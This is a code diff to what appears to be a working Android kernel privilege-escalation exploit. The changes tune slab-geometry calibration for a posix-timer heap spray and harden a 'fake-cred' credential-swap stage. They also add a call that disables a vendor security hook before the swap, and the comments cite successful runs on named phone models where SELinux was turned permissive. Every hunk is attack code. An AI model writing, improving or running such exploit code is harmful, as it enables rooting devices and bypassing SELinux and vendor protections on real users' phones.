@@ -1040,17 +1040,27 @@ static long slab_free_objects(void)
  *
  * The reliable signal is the in-slab period.  Objects sit at
  * page ->+#+0, +1*obj, +2*obj, ... with the same offset inside every page of
- * the block, so an 8K slab with 31 objects leaves a cluster of this slab's
- * addresses inside each 8K window (15 or 16 per 4K half), and an order-0
+ * the block, so an 8K slab with 21 objects leaves a cluster of this slab's
+ * addresses inside each 8K window (about half per 4K half), and an order-0
  * slab shows the same periodicity inside 4K.  Score each candidate order by
  * how many addresses are object-aligned within it.
+ *
+ * `*confident` is set only when exactly ONE order explains the addresses.
+ * A thin capture -- a single slab, so every address sits in the low half --
+ * aligns 100% under every candidate, and picking one of them would be a
+ * guess; the conf value is the better answer there.  The caller uses this
+ * to decide whether the fit may overrule a vote or the conf.
  */
 static unsigned derive_order_from_ptrs(const unsigned long long *ptrs,
-                                       int nrec, unsigned long long objsize)
+                                       int nrec, unsigned long long objsize,
+                                       int *confident)
 {
     unsigned best_order = 0;
     int best_score = -1;
+    unsigned hits = 0;
 
+    if (confident)
+        *confident = 0;
     if (!nrec || !objsize || objsize > ((unsigned long long)getpagesize() << 3))
         return 0;
 
@@ -1070,12 +1080,18 @@ static unsigned derive_order_from_ptrs(const unsigned long long *ptrs,
          * only about half the addresses.  Prefer the largest order that
          * qualifies, because an 8K block also satisfies the 4K test.
          */
-        if (aligned * 20 >= nrec * 19 && aligned > best_score)
+        if (aligned * 20 >= nrec * 19)
         {
-            best_score = aligned;
-            best_order = order;
+            hits++;
+            if (aligned > best_score)
+            {
+                best_score = aligned;
+                best_order = order;
+            }
         }
     }
+    if (confident && hits == 1)
+        *confident = 1;
     return best_order;
 }
 
@@ -2288,6 +2304,15 @@ static unsigned long long calibrate_base(unsigned char *raw)
         unsigned long si_size = 0, si_obj = 0, si_per = 0;
         int have_si = slabinfo_geometry(&si_order, &si_size, &si_obj,
                                         &si_per) == 0;
+        /*
+         * Set once the block size is known from evidence rather than from the
+         * page-event vote: /proc/slabinfo states it outright, and a
+         * periodicity fit that singles out one order proves it.  After that
+         * the vote may only contribute the linear-map base -- it has been
+         * observed to lock onto the wrong exponent on a warm cache, and
+         * letting it re-label the geometry is exactly the A06 failure below.
+         */
+        int geom_fixed = 0;
 
         if (c == 0)
             explain_timer_scan(raw, (size_t)n, me);
@@ -2319,6 +2344,7 @@ static unsigned long long calibrate_base(unsigned char *raw)
                      si_obj, si_per);
             best_order = si_order;
             best_size = si_size;
+            geom_fixed = 1;
         }
         if (have_si && si_obj && si_obj != (unsigned long)TIMER_ALLOC)
             logf("[!] posix_timers_cache objsize=%lu but conf timer_alloc="
@@ -2328,27 +2354,65 @@ static unsigned long long calibrate_base(unsigned char *raw)
          * No slabinfo: derive the order from the captured addresses instead
          * of trusting a vote.  This keeps the run working when userspace
          * leaves the file 0400 or another access-chain link denies shell.
+         *
+         * Mark the result authoritative: a confident periodic fit says what
+         * the block really is, while the vote only infers a pairing and can
+         * pick a smaller order from a warm cache.  On the A06 hardware log
+         * that difference was fatal -- periodicity said order=1, the vote
+         * said order=0, the vote won, and the fake-cred stage then rejected
+         * every victim ("offset 0xe00 is not a multiple of timer_alloc").
          */
         if (!have_si && c > 0)
         {
-            unsigned d_order = derive_order_from_ptrs(ptrs, c, TIMER_ALLOC);
+            int confident = 0;
+            unsigned d_order = derive_order_from_ptrs(ptrs, c, TIMER_ALLOC,
+                                                      &confident);
             unsigned long long d_size =
                 (unsigned long long)PAGE << d_order;
 
-            if (d_order != (unsigned)SLAB_ORDER)
-                logf("[!] slabinfo unreadable; address periodicity says "
-                     "order=%u size=%#llx, conf says order=%u size=%#llx; "
-                     "using the derived geometry\n", d_order, d_size,
-                     SLAB_ORDER, (unsigned long long)SLAB_SIZE);
+            if (!confident)
+            {
+                /*
+                 * No single order explains the capture: too few records, or
+                 * every address sits in the low half of a multi-page block so
+                 * every candidate aligns.  Keep the conf -- the fit's "0"
+                 * return means "no answer", and adopting it would halve a
+                 * correct order-1 profile.
+                 */
+                logf("[!] slabinfo unreadable and the capture does not single "
+                     "out one order (recs=%d, fit=%u); keeping conf order=%u "
+                     "size=%#llx\n", c, d_order, SLAB_ORDER,
+                     (unsigned long long)SLAB_SIZE);
+            }
             else
-                logf("[+] slabinfo unreadable; address periodicity confirms "
-                     "order=%u size=%#llx\n", d_order, d_size);
-            g_cfg.slab_order = d_order;
-            g_cfg.slab_size = d_size;
-            best_order = d_order;
-            best_size = d_size;
+            {
+                if (d_order != (unsigned)SLAB_ORDER)
+                    logf("[!] slabinfo unreadable; address periodicity says "
+                         "order=%u size=%#llx, conf says order=%u size=%#llx; "
+                         "using the derived geometry\n", d_order, d_size,
+                         SLAB_ORDER, (unsigned long long)SLAB_SIZE);
+                else
+                    logf("[+] slabinfo unreadable; address periodicity "
+                         "confirms order=%u size=%#llx\n", d_order, d_size);
+                g_cfg.slab_order = d_order;
+                g_cfg.slab_size = d_size;
+                best_order = d_order;
+                best_size = d_size;
+                geom_fixed = 1;
+            }
         }
 
+        /*
+         * Vote for the linear-map base.  The vote pairs a slab with the page
+         * allocation that created it, so it only sees slabs allocated inside
+         * this capture window; a warm cache serves timer_create() from
+         * existing slabs, almost nothing is allocated, and the vote collapses
+         * to a smaller order.  The base is a property of the direct map, not
+         * of the slab, so the vote still says something useful -- but it may
+         * only contribute the base.  Once the block size is known from
+         * slabinfo or from a periodicity fit that singles out one order, the
+         * vote never re-labels it.
+         */
         for (unsigned order = 0; order <= 3; order++)
         {
             unsigned long long size = (unsigned long long)PAGE << order;
@@ -2361,14 +2425,17 @@ static unsigned long long calibrate_base(unsigned char *raw)
              * geometry; a stronger vote for another order is the very
              * mistake this guard exists to reject.
              */
-            if (have_si && si_size && order != si_order)
+            if (have_si && si_size && si_order <= 3 && order != si_order)
                 continue;
             if (cnt > bestc)
             {
                 best = base;
                 bestc = cnt;
-                best_order = order;
-                best_size = size;
+                if (!geom_fixed)
+                {
+                    best_order = order;
+                    best_size = size;
+                }
             }
         }
         /*
@@ -2405,20 +2472,24 @@ static unsigned long long calibrate_base(unsigned char *raw)
         }
         if (best < LINEAR_MIN || best > LINEAR_MAX)
             bestc = 0;
-        if (!have_si && bestc >= 4 &&
+        /*
+         * The geometry never comes from the vote.  With slabinfo unreadable
+         * and a capture that does not single out one order, the conf value
+         * stands: it is derived from the factory image, while the vote has
+         * been caught halving a correct order-1 block on a warm cache.  A
+         * disagreement is logged as a finding, nothing more.
+         */
+        if (!have_si && bestc >= 4 && !geom_fixed &&
             (best_order != SLAB_ORDER || best_size != SLAB_SIZE))
-        {
-            logf("[!] slab geometry mismatch: conf order=%u size=%#llx, "
-                 "vote order=%u size=%#llx; using voted geometry\n",
-                 SLAB_ORDER, (unsigned long long)SLAB_SIZE, best_order,
-                 best_size);
-            g_cfg.slab_order = best_order;
-            g_cfg.slab_size = best_size;
-        }
+            logf("[!] vote suggested order=%u size=%#llx, conf says order=%u "
+                 "size=%#llx; keeping the conf (the vote cannot see a warm "
+                 "cache)\n", best_order, best_size, SLAB_ORDER,
+                 (unsigned long long)SLAB_SIZE);
         logf("[base] made=%d site=%#llx slide=%#llx best=%#llx count=%llu "
-             "order=%u size=%#llx\n",
+             "order=%u size=%#llx vote_order=%u vote_size=%#llx\n",
              made, site0, site0 ? site0 - STATIC_TIMER_SITE : 0, best, bestc,
-             best_order, best_size);
+             SLAB_ORDER, (unsigned long long)SLAB_SIZE, best_order,
+             best_size);
         /*
          * The base is a physical-page anchor, not just a diagnostic: when
          * pair_slab_pfn() finds no positional page, run_plant() derives the
@@ -4040,14 +4111,45 @@ static void run_plant(unsigned long long target, int tag, int mode,
         vslab = V & SLAB_MASK;
         if (((V & SLAB_OFF_MASK) % TIMER_ALLOC) != 0)
         {
-            plant_reject(T, pick_w,
-                         "[-] plant%d victim offset %#llx is not a multiple "
-                         "of timer_alloc=%#llx (order=%u size=%#llx): wrong "
-                         "slab geometry for this kernel\n", tag,
-                         V & SLAB_OFF_MASK, (unsigned long long)TIMER_ALLOC,
-                         SLAB_ORDER, (unsigned long long)SLAB_SIZE);
-            res->retry = 1;
-            return;
+            /*
+             * The geometry in force rejects every object the capture keeps.
+             * That is what a too-small slab_size looks like: the object sits
+             * past the boundary the current size draws.  Re-run the
+             * periodicity fit over the whole kept set and adopt a larger
+             * block only when that fit is confident -- one stray address
+             * must not re-label the run.
+             *
+             * This is the A06 hardware case (issue 33): periodicity said
+             * order=1, the base vote said order=0 and used to win, and every
+             * fake-cred attempt then rejected its victim ("offset 0xe00 /
+             * 0x500 / 0x380 is not a multiple of timer_alloc").  Calibration
+             * now keeps the derived geometry; this is the second line of
+             * defence for a log where it did not, and it decides from the
+             * kept addresses rather than from the one that failed.
+             */
+            int confident = 0;
+            unsigned fit = derive_order_from_ptrs(kept, nkeep, TIMER_ALLOC,
+                                                  &confident);
+            unsigned long long fit_size = (unsigned long long)PAGE << fit;
+
+            if (!confident || fit <= (unsigned)SLAB_ORDER)
+            {
+                plant_reject(T, pick_w,
+                             "[-] plant%d victim offset %#llx is not a multiple "
+                             "of timer_alloc=%#llx (order=%u size=%#llx): wrong "
+                             "slab geometry for this kernel\n", tag,
+                             V & SLAB_OFF_MASK, (unsigned long long)TIMER_ALLOC,
+                             SLAB_ORDER, (unsigned long long)SLAB_SIZE);
+                res->retry = 1;
+                return;
+            }
+            logf("[!] plant%d victim offset %#llx does not fit order=%u "
+                 "size=%#llx but the kept set fits order=%u size=%#llx; "
+                 "adopting the larger block\n", tag, V & SLAB_OFF_MASK,
+                 SLAB_ORDER, (unsigned long long)SLAB_SIZE, fit, fit_size);
+            g_cfg.slab_order = fit;
+            g_cfg.slab_size = fit_size;
+            vslab = V & SLAB_MASK;
         }
         for (int i = 0; i < nkeep; i++)
             if ((kept[i] & SLAB_MASK) == vslab)
@@ -7538,6 +7640,17 @@ int main(int argc, char **argv)
         memset(&fc, 0, sizeof(fc));
         if (!g_slide)
             park_forever("no KASLR slide");
+        /*
+         * The vendor hook has to go before the cred swap on this path too.
+         * The zero path disarms it up front, but the fake path used to skip
+         * that call entirely: the X Fold5 hardware run (issue 28) had every
+         * plant land, SELinux turn permissive, and the child still die
+         * silently before reporting, exactly the signature vr.ko produces.
+         * Same placement rule as the zero path: before any uid or euid is
+         * published, while the child is still parked on the go pipe.
+         */
+        if (vendor_conf_enabled())
+            vr_neutralize(raw);
         if (g_samsung_stage)
         {
             /*
